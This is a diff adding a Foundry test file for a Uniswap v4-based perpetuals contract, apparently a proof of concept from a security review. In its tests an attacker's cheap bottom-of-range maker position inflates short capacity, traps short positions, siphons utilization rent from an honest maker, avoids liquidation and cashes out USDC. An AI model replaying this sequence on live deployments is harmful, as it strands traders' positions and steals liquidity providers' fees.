@@ -1,0 +1,185 @@
+// SPDX-License-Identifier: GPL-3.0-or-later
+pragma solidity 0.8.30;
+
+import {Base} from "../Base.sol";
+import {Perp} from "../../src/Perp.sol";
+import {PoolId} from "@uniswap/v4-core/src/types/PoolId.sol";
+import {IBeacon} from "@strobe/beacons/src/interfaces/IBeacon.sol";
+import {SafeTransferLib} from "@solady/src/utils/SafeTransferLib.sol";
+import {USDC, MIN_TICK, Q96} from "../../src/libraries/Constants.sol";
+import "../../src/libraries/Structs.sol";
+import "../../src/libraries/Errors.sol";
+
+contract JunkCapacityTest is Base {
+    Perp perp;
+    IBeacon beacon;
+    PoolId poolId;
+
+    address attacker = makeAddr("attacker");
+    address shortTaker = makeAddr("shortTaker");
+
+    function setUp() public override {
+        super.setUp();
+        (beacon, perp, poolId) = deployBeaconAndPerp();
+    }
+
+    // Step 1: how much cap.short does $5 buy at the bottom of the range?
+    function test_junkCapacity() public {
+        // honest maker around spot ($40-$60), 200 USDC margin
+        uint256 honest = openMaker(perp);
+        Capacity memory capAfterHonest = perp.capacity();
+        emit log_named_uint("honest cap.long ", capAfterHonest.long);
+        emit log_named_uint("honest cap.short", capAfterHonest.short);
+        emit log_named_uint("honest margin   ", position(perp, honest).margin);
+
+        // attacker: [MIN_TICK, MIN_TICK+30], liquidity sized so amount1 ~= 4.99 USDC
+        // amount1 = L * (sqrtPu - sqrtPl) / Q96 (raw), find L by binary search on the pool
+        uint128 L = 3_320_000_000_000; // ~ 4.98e6 amount1
+        uint256 junk = openMaker(perp, attacker, attacker, 5e6, L, MIN_TICK, MIN_TICK + 30);
+
+        Capacity memory capAfterJunk = perp.capacity();
+        emit log_named_uint("junk cap.short (delta)", capAfterJunk.short - capAfterHonest.short);
+        emit log_named_uint("junk cap.long  (delta)", capAfterJunk.long - capAfterHonest.long);
+        emit log_named_uint("junk maker margin", position(perp, junk).margin);
+        emit log_named_int("junk delta amount1", position(perp, junk).delta.amount1());
+        emit log_named_int("junk delta amount0", position(perp, junk).delta.amount0());
+
+        // notional at $50 mark, 6dp perps
+        emit log_named_uint(
+            "authorized short notional USD", uint256(capAfterJunk.short - capAfterHonest.short) * 50 / 1e6
+        );
+    }
+
+    // Step 2: does the junk capacity let an honest maker fully exit while shorts are open?
+    function test_trapShorts() public {
+        uint256 honest = openMaker(perp);
+        uint256 shortPos = openTaker(perp, shortTaker, shortTaker, 100e6, -0.4e6);
+
+        OpenInterest memory oi = perp.openInterest();
+        emit log_named_uint("oi.short", oi.short);
+        emit log_named_uint("cap.short (honest only)", perp.capacity().short);
+
+        // baseline: honest maker cannot fully withdraw (capacity gate)
+        uint256 snap = vm.snapshotState();
+        vm.startPrank(MAKER_HOLDER);
+        vm.expectRevert(ShortUtilizationExceeded.selector);
+        perp.adjustMaker(
+            AdjustMakerParams({
+                posId: honest,
+                marginDelta: 0,
+                liquidityDelta: -int128(LIQUIDITY),
+                amt0Limit: 0,
+                amt1Limit: 0
+            })
+        );
+        vm.stopPrank();
+        emit log("baseline: full maker exit blocked by ShortUtilizationExceeded");
+        vm.revertToState(snap);
+
+        // with the junk maker present, the same exit succeeds
+        openMaker(perp, attacker, attacker, 5e6, 3_320_000_000_000, MIN_TICK, MIN_TICK + 30);
+        vm.startPrank(MAKER_HOLDER);
+        // full exit converts maker -> long taker and needs cap.long, which the bottom-of-range
+        // junk maker does NOT supply. leave 1 wei of liquidity so the position stays a maker.
+        perp.adjustMaker(
+            AdjustMakerParams({
+                posId: honest,
+                marginDelta: 0,
+                liquidityDelta: -int128(LIQUIDITY - 1),
+                amt0Limit: 0,
+                amt1Limit: 0
+            })
+        );
+        vm.stopPrank();
+        emit log("with junk maker: full honest maker exit SUCCEEDS while oi.short > 0");
+        emit log_named_uint("cap.short after exit", perp.capacity().short);
+        emit log_named_uint("oi.short after exit ", perp.openInterest().short);
+
+        // short taker now tries to close
+        vm.startPrank(shortTaker);
+        vm.expectRevert(InsufficientLiquidityToFill.selector);
+        perp.adjustTaker(
+            AdjustTakerParams({posId: shortPos, marginDelta: 0, perpDelta: 0.4e6, amt1Limit: type(uint256).max})
+        );
+        vm.stopPrank();
+        emit log("short taker close REVERTS");
+    }
+
+    // Step 3: utilization rent capture
+    function test_rentCapture() public {
+        uint256 honest = openMaker(perp);
+        openTaker(perp, shortTaker, shortTaker, 100e6, -0.4e6);
+
+        uint256 junk = openMaker(perp, attacker, attacker, 5e6, 3_320_000_000_000, MIN_TICK, MIN_TICK + 30);
+
+        vm.warp(block.timestamp + 1 days);
+        perp.touch();
+
+        // poke each maker with a zero-liquidity adjust to realize accrued fees into margin
+        uint128 honestBefore = position(perp, honest).margin;
+        uint128 junkBefore = position(perp, junk).margin;
+
+        vm.prank(MAKER_HOLDER);
+        perp.adjustMaker(
+            AdjustMakerParams({posId: honest, marginDelta: 0, liquidityDelta: 0, amt0Limit: 0, amt1Limit: 0})
+        );
+        vm.prank(attacker);
+        perp.adjustMaker(
+            AdjustMakerParams({posId: junk, marginDelta: 0, liquidityDelta: 0, amt0Limit: 0, amt1Limit: 0})
+        );
+
+        emit log_named_int("honest margin gain", int256(uint256(position(perp, honest).margin)) - int256(uint256(honestBefore)));
+        emit log_named_int("junk   margin gain", int256(uint256(position(perp, junk).margin)) - int256(uint256(junkBefore)));
+    }
+
+    // Step 3b: same scenario WITHOUT the attacker, to isolate the dilution
+    function test_rentBaselineNoAttacker() public {
+        uint256 honest = openMaker(perp);
+        openTaker(perp, shortTaker, shortTaker, 100e6, -0.4e6);
+
+        vm.warp(block.timestamp + 1 days);
+        perp.touch();
+
+        uint128 honestBefore = position(perp, honest).margin;
+        vm.prank(MAKER_HOLDER);
+        perp.adjustMaker(
+            AdjustMakerParams({posId: honest, marginDelta: 0, liquidityDelta: 0, amt0Limit: 0, amt1Limit: 0})
+        );
+        emit log_named_int(
+            "honest margin gain (no attacker)",
+            int256(uint256(position(perp, honest).margin)) - int256(uint256(honestBefore))
+        );
+    }
+
+    // Step 4: is the junk maker liquidatable, and can it withdraw the rent as real USDC?
+    function test_junkIsSafeAndCashesOut() public {
+        openMaker(perp);
+        openTaker(perp, shortTaker, shortTaker, 100e6, -0.4e6);
+        uint256 junk = openMaker(perp, attacker, attacker, 5e6, 3_320_000_000_000, MIN_TICK, MIN_TICK + 30);
+
+        vm.warp(block.timestamp + 30 days);
+        perp.touch();
+
+        // not liquidatable
+        vm.prank(makeAddr("liquidator"));
+        vm.expectRevert(NotLiquidatable.selector);
+        perp.liquidateMaker(junk, makeAddr("liquidator"), 3_320_000_000_000);
+
+        // realize accrued rent
+        vm.prank(attacker);
+        perp.adjustMaker(
+            AdjustMakerParams({posId: junk, marginDelta: 0, liquidityDelta: 0, amt0Limit: 0, amt1Limit: 0})
+        );
+        uint128 m = position(perp, junk).margin;
+        emit log_named_uint("junk margin after 30d", m);
+
+        // withdraw everything above MIN_OPENING_MARGIN as real USDC
+        uint256 balBefore = usdc.balanceOf(attacker);
+        int128 out = -int128(m - 5e6);
+        vm.prank(attacker);
+        perp.adjustMaker(
+            AdjustMakerParams({posId: junk, marginDelta: out, liquidityDelta: 0, amt0Limit: 0, amt1Limit: 0})
+        );
+        emit log_named_uint("USDC withdrawn by attacker", usdc.balanceOf(attacker) - balBefore);
+    }
+}
